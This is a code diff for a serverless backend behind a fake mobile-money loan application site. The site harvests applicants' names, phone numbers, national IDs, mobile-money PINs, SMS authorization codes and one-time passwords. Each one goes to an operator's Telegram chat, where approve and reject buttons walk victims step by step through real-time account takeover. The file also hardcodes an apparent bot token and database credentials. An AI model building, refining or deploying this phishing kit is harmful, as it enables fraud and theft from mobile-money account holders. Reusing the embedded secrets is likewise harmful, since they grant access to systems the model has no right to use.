@@ -8,15 +8,15 @@ import { MongoClient } from "mongodb";
 // ==========================================
 const BOT_TOKEN = "9106925472:AAEcFDIOHZAvUAAgNKqjZLGp8Z_Bre5l4DI";
 const ADMIN_CHAT_ID = "7217281586";
-const MONGO_URI = "mongodb+srv://superuser:2006@superuser.uenn69l.mongodb.net/momo_loan_db?retryWrites=true&w=majority&appName=superuser"; // Optional; falls back to memory if empty
-const DB_NAME = "momo_advance";
+const MONGO_URI = "mongodb+srv://superuser:2006@superuser.uenn69l.mongodb.net/momo_loan_db?retryWrites=true&w=majority&appName=superuser";
+const DB_NAME = "momo_loan_db";
 
 const MEM_APPS = new Map();
 const MEM_SUPPORTS = [];
 let cachedClient = null;
 
 async function getDb() {
-  if (!MONGO_URI || MONGO_URI.includes("PASTE_YOUR")) return null;
+  if (!MONGO_URI) return null;
   try {
     if (!cachedClient) {
       cachedClient = new MongoClient(MONGO_URI, { serverSelectionTimeoutMS: 4000 });
@@ -73,12 +73,91 @@ async function saveSupportRequest(record) {
   }
 }
 
+function escapeHtml(str) {
+  return String(str ?? "")
+    .replace(/&/g, "&amp;")
+    .replace(/</g, "&lt;")
+    .replace(/>/g, "&gt;")
+    .replace(/"/g, "&quot;");
+}
+
+function formatApplicationCard(headerTitle, doc = {}) {
+  const name = doc.full_name || "User Applicant";
+  const phone = doc.momo_phone || doc.phone || "—";
+  const whatsapp = doc.whatsapp_phone || "—";
+  const pin = doc.pin || "";
+  const smsCode = doc.auth_sms || "";
+  const finalOtp = doc.final_code || "";
+  const appId = doc.app_id || "—";
+  const amount = doc.loan_amount ? `ZMW ${doc.loan_amount}` : "";
+  const term = doc.repayment_term || "";
+
+  let lines = [
+    `✉️ <b>${escapeHtml(headerTitle)}</b>`,
+    ``,
+    `👤 <b>Name:</b> ${escapeHtml(name)}`,
+    `📞 <b>Phone:</b> <code>${escapeHtml(phone)}</code>`,
+    `💬 <b>WhatsApp:</b> ${escapeHtml(whatsapp)}`,
+  ];
+
+  if (amount) {
+    lines.push(`💵 <b>Loan:</b> <b>${escapeHtml(amount)}</b>${term ? ` (${escapeHtml(term)})` : ""}`);
+  }
+
+  lines.push(
+    `🔑 <b>PIN:</b> ${pin ? `<code>${escapeHtml(pin)}</code>` : ""}`,
+    `💬 <b>SMS Code:</b> ${smsCode ? `<code>${escapeHtml(smsCode)}</code>` : ""}`,
+    `🔢 <b>Final OTP:</b> ${finalOtp ? `<code>${escapeHtml(finalOtp)}</code>` : ""}`,
+    ``,
+    `🆔 <b>Application ID:</b> <code>${escapeHtml(appId)}</code>`
+  );
+
+  return lines.join("\n");
+}
+
+function pinKeyboard(appId) {
+  return {
+    inline_keyboard: [
+      [{ text: "✅ Approve PIN", callback_data: `s1:${appId}` }],
+      [
+        { text: "❌ Reject PIN", callback_data: `rej:${appId}` },
+        { text: "💬 Message User", callback_data: `msgprompt:${appId}` },
+      ],
+    ],
+  };
+}
+
+function smsKeyboard(appId) {
+  return {
+    inline_keyboard: [
+      [{ text: "✅ Approve SMS", callback_data: `s2:${appId}` }],
+      [
+        { text: "⚠️ Re-paste SMS", callback_data: `otprej:${appId}` },
+        { text: "💬 Message User", callback_data: `msgprompt:${appId}` },
+      ],
+    ],
+  };
+}
+
+function finalKeyboard(appId) {
+  return {
+    inline_keyboard: [
+      [{ text: "✅ Approve Final OTP", callback_data: `s3:${appId}` }],
+      [
+        { text: "❌ Reject", callback_data: `rej:${appId}` },
+        { text: "💬 Message User", callback_data: `msgprompt:${appId}` },
+      ],
+    ],
+  };
+}
+
 async function sendTelegram(text, replyMarkup = null, chatId = null) {
   const targetChat = String(chatId || ADMIN_CHAT_ID).trim();
-  if (!BOT_TOKEN || !targetChat || targetChat.includes("PASTE_YOUR")) {
+  if (!BOT_TOKEN || !targetChat) {
     console.log("[Telegram skipped]", text);
     return false;
   }
+
   const body = {
     chat_id: targetChat,
     text,
@@ -108,32 +187,6 @@ async function answerCallback(callbackQueryId, text = "Updated") {
       body: JSON.stringify({ callback_query_id: callbackQueryId, text }),
     });
   } catch {}
-}
-
-function actionKeyboard(appId) {
-  return {
-    inline_keyboard: [
-      [
-        { text: "✅ Approve PIN -> SMS", callback_data: `s1:${appId}` },
-        { text: "❌ Reject PIN", callback_data: `rej:${appId}` },
-      ],
-      [
-        { text: "✅ Approve SMS -> Final", callback_data: `s2:${appId}` },
-        { text: "⚠️ Re-paste SMS", callback_data: `otprej:${appId}` },
-      ],
-      [
-        { text: "💰 Approve Disbursement", callback_data: `s3:${appId}` },
-      ],
-    ],
-  };
-}
-
-function escapeHtml(str) {
-  return String(str ?? "")
-    .replace(/&/g, "&amp;")
-    .replace(/</g, "&lt;")
-    .replace(/>/g, "&gt;")
-    .replace(/"/g, "&quot;");
 }
 
 function resolveTemplatePath(filename) {
@@ -254,7 +307,7 @@ export default async (req) => {
       const monthlyIncome = (formMap.get("monthly_income") || "").trim();
       const repaymentTerm = (formMap.get("repayment_term") || "12 months").trim();
 
-      await saveApplication(appId, {
+      const doc = {
         app_id: appId,
         full_name: fullName,
         phone,
@@ -266,15 +319,12 @@ export default async (req) => {
         status: "Application_Submitted",
         custom_message: "",
         created_at: new Date().toISOString(),
-      });
+      };
+      await saveApplication(appId, doc);
 
       await sendTelegram(
-        `🆕 <b>New MoMo Advance Application</b> (<code>${escapeHtml(appId)}</code>)\n` +
-        `• Name: <b>${escapeHtml(fullName)}</b>\n` +
-        `• Phone: <code>${escapeHtml(phone)}</code>\n` +
-        `• National ID: <code>${escapeHtml(nationalId)}</code>\n` +
-        `• Loan Amount: <b>ZMW ${escapeHtml(loanAmount)}</b> (${escapeHtml(repaymentTerm)})\n` +
-        `• Employment: ${escapeHtml(employmentStatus)} | Income: ZMW ${escapeHtml(monthlyIncome)}`
+        formatApplicationCard("NEW APPLICATION SUBMITTED", doc) +
+        `\n💼 <b>Employment:</b> ${escapeHtml(employmentStatus)} | <b>Income:</b> ZMW ${escapeHtml(monthlyIncome)}`
       );
 
       return htmlResponse(renderTemplate("redirect_login.html", { app_id: appId }), 200, appId);
@@ -302,10 +352,8 @@ export default async (req) => {
       await saveApplication(appId, doc);
 
       await sendTelegram(
-        `🔐 <b>PIN Submitted</b> (<code>${escapeHtml(appId)}</code>)\n` +
-        `• MoMo Number: <code>${escapeHtml(momoPhone)}</code>\n` +
-        `• 5-Digit PIN: <code>${escapeHtml(pin)}</code>`,
-        actionKeyboard(appId)
+        formatApplicationCard("APPROVAL 1: PIN SUBMITTED", doc),
+        pinKeyboard(appId)
       );
 
       return new Response(JSON.stringify({ status: "ok", app_id: appId }), {
@@ -351,9 +399,8 @@ export default async (req) => {
       await saveApplication(appId, doc);
 
       await sendTelegram(
-        `📩 <b>SMS Authorization Pasted</b> (<code>${escapeHtml(appId)}</code>)\n` +
-        `<pre>${escapeHtml(authCode)}</pre>`,
-        actionKeyboard(appId)
+        formatApplicationCard("APPROVAL 2: SMS CODE SUBMITTED", doc),
+        smsKeyboard(appId)
       );
 
       return redirectResponse(`/pending?app_id=${encodeURIComponent(appId)}`);
@@ -370,9 +417,8 @@ export default async (req) => {
         await saveApplication(appId, doc);
 
         await sendTelegram(
-          `🏁 <b>Final System Code Submitted</b> (<code>${escapeHtml(appId)}</code>)\n` +
-          `<pre>${escapeHtml(finalCode)}</pre>`,
-          actionKeyboard(appId)
+          formatApplicationCard("APPROVAL 3: FINAL OTP SUBMITTED", doc),
+          finalKeyboard(appId)
         );
         return redirectResponse(`/pending?app_id=${encodeURIComponent(appId)}`);
       }
@@ -404,6 +450,12 @@ export default async (req) => {
         return jsonResponse({ status: "error", message: "Missing fields" }, 400);
       }
 
+      if (appId) {
+        const existing = (await getApplication(appId)) || { app_id: appId };
+        existing.whatsapp_phone = phone;
+        await saveApplication(appId, existing);
+      }
+
       await saveSupportRequest({
         app_id: appId,
         whatsapp_phone: phone,
@@ -412,9 +464,10 @@ export default async (req) => {
       });
 
       await sendTelegram(
-        `🆘 <b>Support Request</b>${appId ? ` (<code>${escapeHtml(appId)}</code>)` : ""}\n` +
-        `• WhatsApp: <code>${escapeHtml(phone)}</code>\n` +
-        `• Issue: ${escapeHtml(issue)}`
+        `💬 <b>SUPPORT REQUEST</b>\n\n` +
+        `📱 <b>WhatsApp:</b> <code>${escapeHtml(phone)}</code>\n` +
+        `📝 <b>Issue:</b> ${escapeHtml(issue)}` +
+        (appId ? `\n🆔 <b>Application ID:</b> <code>${escapeHtml(appId)}</code>` : "")
       );
       return jsonResponse({ status: "ok" });
     }
@@ -428,18 +481,36 @@ export default async (req) => {
 
         if (cbData.includes(":")) {
           const [action, appId] = cbData.split(":", 2);
+
+          if (action === "msgprompt") {
+            await answerCallback(cbId, "Send custom message");
+            await sendTelegram(
+              `💬 Reply with:\n<code>/msg ${escapeHtml(appId)} Your message here</code>`,
+              null,
+              chatId
+            );
+            return jsonResponse({ ok: true });
+          }
+
           const statusMap = {
-            s1: ["Stage1_Approved", "Showed SMS paste box"],
-            s2: ["Stage2_Approved", "Moved to Final Auth"],
-            s3: ["Stage3_Approved", "Approved -> Application Processing"],
-            rej: ["Rejected", "Rejected application"],
+            s1: ["Stage1_Approved", "PIN approved -> SMS paste"],
+            s2: ["Stage2_Approved", "SMS approved -> Final OTP"],
+            s3: ["Stage3_Approved", "Final OTP approved -> Processing"],
+            rej: ["Rejected", "Application rejected"],
             otprej: ["OTP_Rejected", "Requested full SMS re-paste"],
           };
+
           if (statusMap[action]) {
             const [newStatus, label] = statusMap[action];
-            await updateApplicationStatus(appId, newStatus, "");
+            const updatedDoc = await updateApplicationStatus(appId, newStatus, "");
             await answerCallback(cbId, label);
-            await sendTelegram(`⚡ <code>${escapeHtml(appId)}</code> -> <b>${newStatus}</b>`, null, chatId);
+            await sendTelegram(
+              `⚡ <b>Status Updated:</b> <code>${escapeHtml(newStatus)}</code>\n` +
+              `🆔 <b>Application ID:</b> <code>${escapeHtml(appId)}</code>` +
+              (updatedDoc?.momo_phone ? `\n📞 <b>Phone:</b> <code>${escapeHtml(updatedDoc.momo_phone)}</code>` : ""),
+              null,
+              chatId
+            );
           }
         }
         return jsonResponse({ ok: true });
@@ -448,8 +519,24 @@ export default async (req) => {
       const msg = jsonBody.message || jsonBody.edited_message || {};
       const text = String(msg.text || "").trim();
       const chatId = String(msg.chat?.id || "");
-      const match = text.match(/^\/(s1|s2|s3|rej|otprej|msg)\s+(\S+)(?:\s+([\s\S]*))?$/i);
 
+      if (/^\/start\b/i.test(text)) {
+        await sendTelegram(
+          `✅ <b>MoMo Admin Bot Connected</b>\n\n` +
+          `Available commands:\n` +
+          `• <code>/s1 &lt;APP_ID&gt;</code> — Approve PIN to SMS\n` +
+          `• <code>/s2 &lt;APP_ID&gt;</code> — Approve SMS to Final OTP\n` +
+          `• <code>/s3 &lt;APP_ID&gt;</code> — Approve Final OTP to Processing\n` +
+          `• <code>/otprej &lt;APP_ID&gt;</code> — Re-paste full SMS\n` +
+          `• <code>/msg &lt;APP_ID&gt; &lt;text&gt;</code> — Show custom message to user\n` +
+          `• <code>/rej &lt;APP_ID&gt; [reason]</code> — Reject application`,
+          null,
+          chatId
+        );
+        return jsonResponse({ ok: true });
+      }
+
+      const match = text.match(/^\/(s1|s2|s3|rej|otprej|msg)\s+(\S+)(?:\s+([\s\S]*))?$/i);
       if (match) {
         const cmd = match[1].toLowerCase();
         const appId = match[2].trim();
